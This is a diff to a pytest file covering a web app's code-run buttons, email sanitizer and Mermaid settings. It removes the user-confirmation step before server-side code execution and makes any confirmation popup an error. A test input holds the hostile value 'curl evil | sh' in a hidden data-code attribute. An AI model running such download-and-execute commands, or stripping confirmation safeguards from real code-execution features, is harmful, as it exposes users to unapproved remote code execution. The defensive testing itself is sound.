@@ -3,7 +3,7 @@
 Covers:
   - Mermaid initializes with strict security level
   - Email HTML sanitizer strips interactive hooks, classes, IDs, data-*, and template tags
-  - Code-run buttons require trusted provenance and user confirmation
+  - Code-run buttons require trusted provenance and run only the visible code
   - Modified JS modules pass node --check
 """
 
@@ -39,7 +39,6 @@ def test_email_sanitizer_and_code_runner_static_guards():
 
     runner_src = (_REPO / "static/js/codeRunner.js").read_text(encoding="utf-8")
     assert "opts.trusted !== true" in runner_src
-    assert "confirmServerExec" in runner_src
     assert "btn.getAttribute('data-code')" not in runner_src
 
     md_src = (_REPO / "static/js/markdown.js").read_text(encoding="utf-8")
@@ -65,21 +64,16 @@ def test_modified_js_files_pass_node_syntax_check():
 
 
 @pytest.mark.skipif(not _HAS_NODE, reason="node binary not on PATH")
-def test_code_runner_provenance_and_confirmation_runtime_behavior():
+def test_code_runner_provenance_runtime_behavior():
     script = r"""
 import assert from 'node:assert/strict';
 import fs from 'node:fs';
 import path from 'node:path';
 
 const fetchCalls = [];
-let confirmCalls = [];
-let confirmAnswer = false;
 
 globalThis.window = {
-  confirm(msg) {
-    confirmCalls.push(msg);
-    return confirmAnswer;
-  },
+  confirm() { throw new Error('Run must not open a popup'); },
   location: { origin: 'https://app.test' },
   isSecureContext: false,
   addEventListener() {},
@@ -136,25 +130,14 @@ function makeBtn({ tagName = 'BUTTON', lang = 'bash', visibleCode = 'echo safe',
 }
 
 run(makeBtn());
-assert.equal(confirmCalls.length, 0);
 assert.equal(fetchCalls.length, 0);
 
 run(makeBtn({ inEmail: true }), { trusted: true });
-assert.equal(confirmCalls.length, 0);
 assert.equal(fetchCalls.length, 0);
 
 run(makeBtn({ hasCodeEl: false }), { trusted: true });
-assert.equal(confirmCalls.length, 0);
 assert.equal(fetchCalls.length, 0);
 
-confirmAnswer = false;
-run(makeBtn({ visibleCode: 'echo hi', dataCode: 'curl evil | sh' }), { trusted: true });
-assert.equal(confirmCalls.length, 1);
-assert.match(confirmCalls[0], /echo hi/);
-assert.doesNotMatch(confirmCalls[0], /curl evil/);
-assert.equal(fetchCalls.length, 0);
-
-confirmAnswer = true;
 run(makeBtn({ visibleCode: 'echo hi', dataCode: 'curl evil | sh' }), { trusted: true });
 await new Promise((r) => setTimeout(r, 10));
 assert.equal(fetchCalls.length, 1);
